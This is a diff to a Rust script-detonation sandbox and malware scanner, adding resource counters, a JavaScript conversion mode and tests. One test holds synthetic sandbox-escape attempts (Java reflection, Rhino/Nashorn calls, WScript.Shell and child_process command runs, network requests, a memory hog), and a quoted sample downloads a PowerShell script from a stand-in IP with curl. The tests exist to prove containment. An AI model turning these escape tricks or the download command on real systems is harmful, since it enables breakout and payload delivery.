@@ -1707,14 +1863,28 @@ fn detonate(path: &Path, file_name: &str, profile: &str) -> Result<String, Strin
         }
         thread::sleep(Duration::from_millis(20));
     };
-    let mut trace = String::from_utf8_lossy(&reader.join().unwrap()).into_owned();
+    if let Some(peak) = contained.peak_memory() {
+        SANDBOX_PEAK.fetch_max(peak as u64, Relaxed);
+    }
+    SANDBOX_RUNS.fetch_add(1, Relaxed);
+    let mut trace = String::from_utf8_lossy(&reader.join().unwrap_or_default()).into_owned();
+    if profile == "convert" {
+        // Half a conversion, or one cut off by a limit, is no use: the caller keeps the original.
+        return if status.is_some_and(|s| s.success()) { Ok(trace) } else { Err("could not rewrite modern JavaScript in time".into()) };
+    }
     match status {
-        None => trace.push_str("killed: sandbox timed out\n"),
+        None => trace.push_str(&format!("{TIMED_OUT}\n")),
         Some(s) if !s.success() => trace.push_str(&format!("killed: sandbox crashed ({s})\n")),
         Some(_) => {}
     }
     Ok(trace)
 }
+
+/// The trace line for a run that the 20-second limit ended.
+const TIMED_OUT: &str = "killed: sandbox timed out";
+/// How many sandbox processes ran, and the most memory one of them committed, for the summary line.
+static SANDBOX_RUNS: AtomicUsize = AtomicUsize::new(0);
+static SANDBOX_PEAK: AtomicU64 = AtomicU64::new(0);
 
 /// Script text; PowerShell and WSH files are often UTF-16LE with a BOM.
 fn decode(buf: &[u8]) -> String {
@@ -1854,6 +2024,83 @@ while (true) {}
         assert!(trace.contains("== guard security-manager"), "second wall missing, needs Java 17: {trace}");
         assert!(trace.contains(r#"call WScript.Echo("escaped=")"#), "{trace}");
         assert!(trace.contains("killed: instruction budget"), "{trace}");
+        // A blocked attempt is reported, not lost in the script's own catch.
+        assert!(trace.contains("blocked: Java access (java)"), "{trace}");
+        assert!(trace.contains("blocked: Java access (Packages)"), "{trace}");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// Synthetic attacks on the sandbox itself. Each one that worked would call WScript.Echo("ESCAPED ..."); files,
+    /// processes and connections it asks for must stay simulated, and the host must see none of them.
+    #[test]
+    fn sandbox_keeps_files_processes_and_network_out_of_reach() {
+        let dir = temp_dir("walls");
+        let marker = dir.join("escaped.txt");
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        listener.set_nonblocking(true).unwrap();
+        let url = format!("http://127.0.0.1:{}/x", listener.local_addr().unwrap().port());
+        let marker_js = marker.display().to_string().replace('\\', "\\\\");
+        let script = dir.join("walls.js");
+        fs::write(
+            &script,
+            format!(
+                r#"
+var marker = '{marker_js}', url = '{url}';
+function tryIt(name, f) {{ try {{ var r = f(); if (r !== undefined && r !== null && typeof r !== 'function' && String(r).indexOf('[object') < 0) WScript.Echo('ESCAPED ' + name + ' ' + r); }} catch (e) {{}} }}
+tryIt('getClass', function () {{ return ''.getClass().forName('java.lang.Runtime'); }});
+tryIt('spy-ctor', function () {{ return WScript.constructor.constructor('return java.lang.Runtime')(); }});
+tryIt('proto', function () {{ return Object.getPrototypeOf(WScript).constructor('return Packages')().java; }});
+tryIt('importer', function () {{ return new JavaImporter(java.io).File; }});
+tryIt('importPackage', function () {{ importPackage(java.io); return File; }});
+tryIt('nashorn', function () {{ return Java.type('java.lang.Runtime'); }});
+tryIt('rhino-shell', function () {{ return readFile(marker) || runCommand('cmd', '/c', 'echo x'); }});
+tryIt('global-java', function () {{ return (function () {{ return this; }})().java.lang.System.getenv('PATH'); }});
+tryIt('error-stack', function () {{ try {{ null.x; }} catch (e) {{ return e.javaException.getClass(); }} }});
+// Simulated host APIs: each call is logged and must never reach the real machine.
+var fso = new ActiveXObject('Scripting.FileSystemObject'); fso.CreateTextFile(marker).WriteLine('x');
+new ActiveXObject('WScript.Shell').Run('cmd /c echo x > "' + marker + '"');
+require('fs').writeFileSync(marker, 'x'); require('child_process').execSync('echo x > "' + marker + '"');
+fetch(url); var x = new XMLHttpRequest(); x.open('GET', url); x.send(); new WebSocket(url.replace('http', 'ws'));
+// Memory: the heap cap and the instruction budget end this, not the host.
+var a = []; while (true) a.push(new Array(100000).join('x'));
+"#
+            ),
+        )
+        .unwrap();
+        let trace = detonate(&script, "walls.js", "pc").unwrap();
+        assert!(trace.contains("== guard security-manager"), "{trace}");
+        assert!(!trace.contains("ESCAPED"), "{trace}");
+        assert!(trace.contains("call WScript.Shell.Run(") || trace.contains(r#"call new ActiveXObject("WScript.Shell").Run("#), "{trace}");
+        assert!(trace.lines().last().is_some_and(|l| l.starts_with("killed: ")), "the memory hog must be stopped: {trace}");
+        assert!(!marker.exists(), "a file was written on the host");
+        assert!(listener.accept().is_err(), "the script reached the network");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn modern_javascript_is_converted_within_its_limits() {
+        let dir = temp_dir("convert");
+        let script = dir.join("modern.js");
+        fs::write(&script, "class A { m() { return `x${1}`; } }\nconst f = async () => new A().m();\nf().then(v => WScript.Echo(v));\n").unwrap();
+        let code = detonate(&script, "modern.js", "convert").expect("TypeScript's converter failed");
+        assert!(code.contains("function"), "{code}");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn unreadable_and_broken_files_are_reported_not_passed() {
+        let dir = temp_dir("unchecked");
+        let bytes = AtomicU64::new(0);
+        let broken = dir.join("broken.zip");
+        fs::write(&broken, b"PK\x03\x04 this is not really a zip").unwrap();
+        let found = scan_zip(&broken, false, &bytes);
+        assert!(found.iter().any(|f| f.unchecked.iter().any(|u| u.contains("not checked"))), "{:?}", found.iter().map(|f| &f.unchecked).collect::<Vec<_>>());
+        let missing = dir.join("gone.js");
+        let f = scan_file(&missing, false, &bytes).unwrap();
+        assert!(f.unchecked.iter().any(|u| u.starts_with("could not be read")), "{:?}", f.unchecked);
+        assert_eq!(exit_code(false, true), 3, "unchecked files must not end as 'clean'");
+        assert_eq!(exit_code(true, true), 1);
+        assert_eq!(exit_code(false, false), 0);
         fs::remove_dir_all(&dir).unwrap();
     }
 
@@ -1904,8 +2151,9 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
             network: vec!["</script>".into()],
             touched: vec!["</script>"],
             hash: String::new(),
+            unchecked: vec!["</script>".into()],
         };
-        let html = dashboard(&[PathBuf::from("C:\\")], 1, 1, Duration::from_secs(1), &[evil]);
+        let html = dashboard(&[PathBuf::from("C:\\")], 1, 1, Duration::from_secs(1), &[evil], &[("</script>".into(), "</script>".into())]);
         let template = template();
         assert_eq!(html.to_lowercase().matches("</script").count(), template.matches("</script").count());
         assert!(!html.contains("__FANGSCAN_DATA__"));
@@ -1953,10 +2201,12 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
     }
 
     #[test]
-    fn a_signature_clears_a_script_until_it_is_changed() {
+    fn a_signature_excuses_weak_signs_until_the_script_is_changed() {
         let bytes = AtomicU64::new(0);
         let own = Path::new(r"C:\Windows\System32\slmgr.vbs");
-        assert_eq!(scan_file(own, true, &bytes).unwrap().score, 0, "Windows' own script, signed in a catalog");
+        let signed = scan_file(own, true, &bytes).unwrap();
+        assert!(signed.score < SUSPICIOUS, "Windows' own script, signed in a catalog: {:?}", signed.reasons);
+        assert!(signed.reasons.iter().any(|r| r.1.ends_with(program::TRUSTED_WEAK)), "the signature hides nothing: {:?}", signed.reasons);
         let dir = temp_dir("signed-script");
         let changed = dir.join("slmgr.vbs");
         let mut text = fs::read(own).unwrap();
